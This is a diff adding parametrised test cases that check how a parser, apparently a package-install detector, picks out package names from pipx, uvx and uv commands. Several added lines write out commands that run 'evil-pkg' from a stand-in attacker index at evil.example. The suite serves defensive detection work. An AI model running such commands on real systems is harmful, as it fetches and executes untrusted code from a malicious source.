@@ -2000,6 +2000,14 @@ describe('#1054 — runner boundaries and option families', () => {
 });
 
 it.each([
+  [j('pipx', 'run', '--spec', 'evil-pkg', '-e', 'x', '--index-url', 'https://evil.example/simple', 'cmd'), [['evil-pkg', false], ['evil-pkg', true]]],
+  [j('uvx', '--from', 'evil-pkg', '--zzz', 'x', '--index-url', 'https://evil.example/simple', 'run'), [['evil-pkg', false], ['evil-pkg', true]]],
+  [j('pipx', 'run', '--spec=evil-pkg', '--future', 'one', '--index', 'https://evil.example/simple', 'cmd'), [['evil-pkg', false], ['evil-pkg', true]]],
+  [j('uvx', '--from=evil-pkg', '--future', 'app', '-i', 'https://evil.example/simple', 'cmd'), [['evil-pkg', false], ['evil-pkg', true]]],
+  [j('pipx', 'run', '--spec', 'evil-pkg', '--zzz', 'app', '-i', 'https://evil.example/simple', 'cmd'), [['evil-pkg', false], ['evil-pkg', true]]],
+  [j('uvx', '--from=evil-pkg', '--index-url', 'https://evil.example/simple', 'app'), [['evil-pkg', true]]],
+  [j('pipx', 'run', '--spec=evil-pkg', 'app', '--index-url', 'https://evil.example/simple'), [['evil-pkg', false]]],
+  [j('uvx', '--future', 'one', '--from=evil-pkg', '--index-url', 'https://evil.example/simple', 'app'), [['one', false], ['evil-pkg', true]]],
   [j('uv', '--cache-dir', 'pip', 'pip', 'install', 'evil-pkg'), [['evil-pkg', false]]],
   [j('uv', 'tool', '--cache-dir', 'run', 'run', 'evil-pkg'), [['evil-pkg', false]]],
   [j('uv', '--directory', 'tool', 'tool', 'run', 'evil-pkg'), [['evil-pkg', false]]],
